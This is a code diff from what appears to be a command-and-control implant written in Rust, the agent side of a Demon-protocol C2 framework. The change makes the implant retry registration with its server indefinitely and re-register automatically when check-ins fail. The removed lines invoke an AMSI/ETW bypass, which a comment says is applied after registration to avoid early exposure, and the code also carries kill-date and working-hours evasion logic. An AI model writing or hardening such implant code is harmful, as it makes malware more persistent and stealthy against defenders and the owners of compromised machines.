@@ -1,7 +1,5 @@
 //! Legacy Demon-protocol run-loop and checkin flow.
 
-use std::time::Duration;
-
 use red_cell_common::crypto::{ctr_blocks_for_len, decrypt_agent_data_at_offset};
 use red_cell_common::demon::{DemonCommand, DemonMessage};
 use tracing::{info, warn};
@@ -16,12 +14,6 @@ use super::screen_bridge::ScreenTransport;
 use super::working_hours::{
     current_local_time, is_within_working_hours_at, sleep_until_working_hours,
 };
-
-/// Attempts for DEMON_INIT / ECDH registration before giving up (HTTP + optional DoH per try).
-const INIT_HANDSHAKE_MAX_ATTEMPTS: u32 = 5;
-
-/// Initial backoff between registration attempts (exponential, capped).
-const INIT_HANDSHAKE_BACKOFF_START_MS: u64 = 400;
 
 impl SpecterAgent {
     /// Check whether the configured kill date has been reached.
@@ -98,70 +90,17 @@ impl SpecterAgent {
             return Ok(());
         }
 
+        // 注册阶段统一走「无限重试」路径：master 重启期间注册失败不再退出进程，
+        // 而是按指数退避（400 ms 起，8 s 封顶）持续重试，只有 kill date 才放弃。
+        // ECDH 与 DEMON_INIT 的差异只在 `register_with_retry` 内部按 profile 分流。
         if self.config.listener_pub_key.is_some() {
-            let mut backoff_ms = INIT_HANDSHAKE_BACKOFF_START_MS;
-            let mut last_err: Option<SpecterError> = None;
-            for attempt in 1..=INIT_HANDSHAKE_MAX_ATTEMPTS {
-                match self.ecdh_init_handshake().await {
-                    Ok(()) => {
-                        // 注册成功后再改宿主进程的 AMSI/ETW 入口，避免启动即暴露。
-                        self.apply_amsi_etw_bypass();
-                        return self.run_ecdh_loop().await;
-                    }
-                    Err(e) => {
-                        warn!(
-                            agent_id = format_args!("0x{:08X}", self.agent_id),
-                            attempt,
-                            max = INIT_HANDSHAKE_MAX_ATTEMPTS,
-                            error = %e,
-                            "ECDH registration failed"
-                        );
-                        last_err = Some(e);
-                        if attempt < INIT_HANDSHAKE_MAX_ATTEMPTS {
-                            tokio::time::sleep(Duration::from_millis(backoff_ms)).await;
-                            backoff_ms = (backoff_ms * 2).min(8_000);
-                        }
-                    }
-                }
-            }
-            return Err(match last_err {
-                Some(e) => e,
-                None => SpecterError::Transport(
-                    "ECDH registration retries exhausted (no error recorded)".into(),
-                ),
-            });
+            self.register_with_retry().await;
+            return self.run_ecdh_loop().await;
         }
+        self.register_with_retry().await;
 
-        let mut backoff_ms = INIT_HANDSHAKE_BACKOFF_START_MS;
-        let mut last_err: Option<SpecterError> = None;
-        for attempt in 1..=INIT_HANDSHAKE_MAX_ATTEMPTS {
-            match self.init_handshake().await {
-                Ok(()) => {
-                    last_err = None;
-                    break;
-                }
-                Err(e) => {
-                    warn!(
-                        agent_id = format_args!("0x{:08X}", self.agent_id),
-                        attempt,
-                        max = INIT_HANDSHAKE_MAX_ATTEMPTS,
-                        error = %e,
-                        "DEMON_INIT handshake failed"
-                    );
-                    last_err = Some(e);
-                    if attempt < INIT_HANDSHAKE_MAX_ATTEMPTS {
-                        tokio::time::sleep(Duration::from_millis(backoff_ms)).await;
-                        backoff_ms = (backoff_ms * 2).min(8_000);
-                    }
-                }
-            }
-        }
-        if let Some(e) = last_err {
-            return Err(e);
-        }
-
-        // 传统 Demon 协议同样在首次注册成功后应用绕过补丁。
-        self.apply_amsi_etw_bypass();
+        // 连续心跳/取任务失败计数：达到阈值即判定旧会话已失效并重新注册。
+        let mut failure_streak: u32 = 0;
 
         loop {
             // ── Kill-date check ─────────────────────────────────────────
@@ -183,23 +122,38 @@ impl SpecterAgent {
 
             // Heartbeat — lets the server record liveness; response is normally NOJOB.
             if let Err(e) = self.checkin().await {
+                failure_streak += 1;
                 warn!(
                     agent_id = format_args!("0x{:08X}", self.agent_id),
+                    failure_streak,
                     error = %e,
                     "checkin failed, will retry"
                 );
+                // 连击达到阈值：多半是 master 重启后旧会话表已重建，清空本地
+                // 密钥状态并重新注册，而不是继续拿死会话发包。
+                if Self::session_failure_limit_reached(failure_streak) {
+                    self.recover_session().await;
+                    failure_streak = 0;
+                }
                 continue;
             }
+            failure_streak = 0;
 
             // Request and dispatch any queued server tasking.
             let message = match self.get_job().await {
                 Ok(m) => m,
                 Err(e) => {
+                    failure_streak += 1;
                     warn!(
                         agent_id = format_args!("0x{:08X}", self.agent_id),
+                        failure_streak,
                         error = %e,
                         "get_job failed, will retry"
                     );
+                    if Self::session_failure_limit_reached(failure_streak) {
+                        self.recover_session().await;
+                        failure_streak = 0;
+                    }
                     continue;
                 }
             };
